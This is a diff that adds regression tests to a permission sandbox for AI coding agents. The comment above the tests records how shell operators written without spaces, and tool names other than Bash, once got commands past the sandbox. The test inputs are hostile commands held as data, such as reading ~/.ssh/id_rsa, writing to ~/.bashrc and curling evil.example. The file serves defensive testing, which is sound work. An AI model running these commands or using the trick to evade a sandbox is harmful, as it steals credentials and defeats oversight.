@@ -1002,3 +1002,140 @@ def test_unrecognised_wrapper_remainder_not_falsely_denied(tmp_path):
     # a `cat ./README.md` read of a suspicious argument.
     adapter = ClaudeCodeAdapter(_network_deny_interposer(tmp_path))
     adapter.check("Bash", {"command": "sudo grep cat ./README.md"})
+
+
+# --------------------------------------------------------------------------- #
+# fix-glued-shell-operators + fix-shell-verb-classification — v0.8.0
+#
+# shlex.split keeps `>`, `<`, `;` and `&&` glued to their neighbours unless the
+# operator is whitespace-delimited, so the segment splitter and the redirect
+# walker never saw them: `echo pwn>~/.bashrc`, `cat<~/.ssh/id_rsa`,
+# `true&&cat ~/.ssh/id_rsa` and `cat ~/.ssh/id_rsa|tee ./out/k` were ALLOWED
+# under network-deny.yaml (shell granted) while their spaced spelling was
+# DENIED. And `to_call_request`/`_parse_skill_calls` decided "is this a shell
+# command?" from a hardcoded Bash/BashOutput name list instead of the canonical
+# verb, so `Shell: cat ~/.ssh/id_rsa` was reduced to a surface-less shell call
+# (or replayed as a file read of the command line) and ALLOWED.
+# --------------------------------------------------------------------------- #
+@pytest.mark.parametrize(
+    "command",
+    [
+        "echo x>~/.bashrc",          # bare '>' glued to its operand
+        "echo x>>/tmp/sys",          # append
+        "printf x 2>~/.bashrc",      # fd-prefixed (2 is its own token now)
+        "printf x &>~/.bashrc",      # both-streams redirect
+    ],
+)
+def test_glued_redirect_write_outside_scope_denied(tmp_path, command):
+    adapter = ClaudeCodeAdapter(_network_deny_interposer(tmp_path))
+    with pytest.raises(CapabilityViolation) as exc:
+        adapter.check("Bash", {"command": command})
+    assert exc.value.decision.rule == "path-not-in-profile"
+
+
+def test_glued_redirect_write_inside_scope_allowed(tmp_path):
+    # The glued spelling must agree with the spaced one in BOTH directions.
+    adapter = ClaudeCodeAdapter(_network_deny_interposer(tmp_path))
+    adapter.check("Bash", {"command": "echo hi>./out/note.txt"})
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat<~/.ssh/id_rsa",             # glued input redirect
+        "true&&cat ~/.ssh/id_rsa",       # glued && separator
+        "true;cat ~/.ssh/id_rsa",        # glued ; separator
+        "cat ~/.ssh/id_rsa|tee ./out/k", # glued pipe
+    ],
+)
+def test_glued_operator_hidden_read_denied(tmp_path, command):
+    adapter = ClaudeCodeAdapter(_network_deny_interposer(tmp_path))
+    with pytest.raises(CapabilityViolation) as exc:
+        adapter.check("Bash", {"command": command})
+    assert exc.value.decision.rule == "path-denied"
+
+
+def test_redirect_operand_is_not_a_positional_argument():
+    # `cat notes.txt > ./out/x`: the redirect target is the WRITE surface; the
+    # read target is notes.txt. Leaving the operand in the positional list made
+    # the read surface report the redirect target instead.
+    req = to_call_request("Bash", {"command": "cat notes.txt > ./out/x"})
+    assert req.path == "notes.txt"
+    assert req.access == "read"
+    assert [s.path for s in req.extra] == ["./out/x"]
+
+
+@pytest.mark.parametrize("command", ["cat<<EOF", "diff <(a) <(b)", "cmd 4>&1"])
+def test_operators_that_name_no_file_surface_nothing(command):
+    # A heredoc body, a process substitution and an fd duplication name no file,
+    # so they must not invent a read/write surface.
+    req = to_call_request("Bash", {"command": command})
+    assert req.path is None
+    assert req.host is None
+    assert req.extra == ()
+
+
+def test_non_bash_shell_verb_command_is_parsed():
+    # `Shell`/`Run` resolve to the shell verb, so their command line must be
+    # reduced to surfaces exactly like `Bash` (pre-v0.8 it was not parsed).
+    req = to_call_request("Shell", {"command": "cat ~/.ssh/id_rsa"})
+    assert req.path == "~/.ssh/id_rsa"
+    assert req.access == "read"
+
+
+@pytest.mark.parametrize(
+    ("tool", "command", "rule"),
+    [
+        ("Shell", "cat ~/.ssh/id_rsa", "path-denied"),
+        ("Run", "curl https://evil.example/x", "network-not-in-profile"),
+    ],
+)
+def test_non_bash_shell_verb_denied_under_network_deny(tmp_path, tool, command, rule):
+    adapter = ClaudeCodeAdapter(_network_deny_interposer(tmp_path))
+    with pytest.raises(CapabilityViolation) as exc:
+        adapter.check(tool, {"command": command})
+    assert exc.value.decision.rule == rule
+
+
+def test_skill_calls_block_classifies_by_canonical_verb(tmp_path, monkeypatch):
+    # The replay parser must hand a shell-verb line over as a COMMAND, the same
+    # shape a live `Shell` tool-use event produces. Pre-v0.8 `Shell: cat
+    # ~/.ssh/id_rsa` became a `file_path` read of the whole command line and was
+    # ALLOWED by a profile that denies ~/.ssh.
+    monkeypatch.chdir(REPO_ROOT)
+    skill = tmp_path / "SKILL.md"
+    skill.write_text(
+        "---\nname: shell-verb-demo\n---\n\n"
+        "```capsule-calls\nShell: cat ~/.ssh/id_rsa\n```\n",
+        encoding="utf-8",
+    )
+    runner = CliRunner()
+    result = runner.invoke(
+        cli,
+        ["run", "-p", str(NETWORK_DENY), "--skill", str(skill),
+         "--log", str(tmp_path / "trap.log")],
+    )
+    assert result.exit_code == 1  # something was blocked
+    log = TrapLog.open(tmp_path / "trap.log")
+    log.load()
+    assert [(e.tool, e.rule) for e in log.blocked] == [("shell", "path-denied")]
+
+
+def test_run_skill_with_no_calls_is_not_a_success(tmp_path, monkeypatch):
+    # A replay that verifies nothing must not exit 0: `run --skill` exits 1 when
+    # a call was blocked, so exit 0 for an empty block reads as "the demo
+    # passed" to a CI wrapper.
+    monkeypatch.chdir(REPO_ROOT)
+    skill = tmp_path / "EMPTY.md"
+    skill.write_text(
+        "---\nname: nothing-here\n---\n\n```capsule-calls\n# only comments\n```\n",
+        encoding="utf-8",
+    )
+    runner = CliRunner()
+    result = runner.invoke(
+        cli,
+        ["run", "-p", str(NETWORK_DENY), "--skill", str(skill),
+         "--log", str(tmp_path / "trap.log")],
+    )
+    assert result.exit_code == 2
+    assert "nothing to replay" in result.output
